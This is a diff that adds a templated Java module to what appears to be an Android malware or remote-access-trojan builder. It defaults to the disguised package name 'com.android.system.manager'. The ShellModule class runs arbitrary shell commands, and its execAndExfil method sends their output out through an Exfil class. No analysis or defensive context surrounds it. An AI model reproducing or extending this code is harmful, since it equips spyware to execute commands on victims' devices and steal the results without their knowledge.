@@ -1,0 +1,23 @@
+package {{ config.android.package | default('com.android.system.manager') }}.modules;
+
+import {{ config.android.package | default('com.android.system.manager') }}.Exfil;
+import java.io.*;
+
+public class ShellModule {
+    public static String exec(String cmd) {
+        try {
+            Process p = Runtime.getRuntime().exec(new String[]{"sh", "-c", cmd});
+            BufferedReader r = new BufferedReader(new InputStreamReader(p.getInputStream()));
+            StringBuilder sb = new StringBuilder();
+            String line;
+            while ((line = r.readLine()) != null) sb.append(line).append("\n");
+            p.waitFor();
+            return sb.toString();
+        } catch (Exception e) { return e.getMessage(); }
+    }
+
+    public static void execAndExfil(String cmd) {
+        String out = exec(cmd);
+        if (out != null && !out.isEmpty()) Exfil.send("SHELL", out);
+    }
+}
